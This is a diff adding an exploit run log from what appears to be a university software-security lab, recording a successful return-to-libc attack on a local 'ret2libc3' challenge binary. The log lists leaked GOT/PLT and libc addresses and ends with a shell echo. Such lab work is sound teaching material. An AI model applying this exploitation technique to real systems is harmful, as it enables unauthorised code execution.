@@ -1,0 +1,7 @@
+[*] puts@plt=0x8048460 puts@got=0x804a018 main=0x8048618
+[x] Starting local process '/mnt/d/documents/postgraduate/1-1/SoftwareSecurity/homework/lab2/山雨冬_202628014629002_EX2A/山雨冬_202628014629002_ex2A_src/challenges/ret2libc3/bin/ret2libc3'
+[+] Starting local process '/mnt/d/documents/postgraduate/1-1/SoftwareSecurity/homework/lab2/山雨冬_202628014629002_EX2A/山雨冬_202628014629002_ex2A_src/challenges/ret2libc3/bin/ret2libc3': pid 1077
+[*] puts=0xf7dda290 libc_base=0xf7d67000 system=0xf7daf180 binsh=0xf7f240d5
+[*] shell 回显: b'PWNED_ret2libc3'
+[*] Stopped process '/mnt/d/documents/postgraduate/1-1/SoftwareSecurity/homework/lab2/山雨冬_202628014629002_EX2A/山雨冬_202628014629002_ex2A_src/challenges/ret2libc3/bin/ret2libc3' (pid 1077)
+[+] ret2libc3 成功
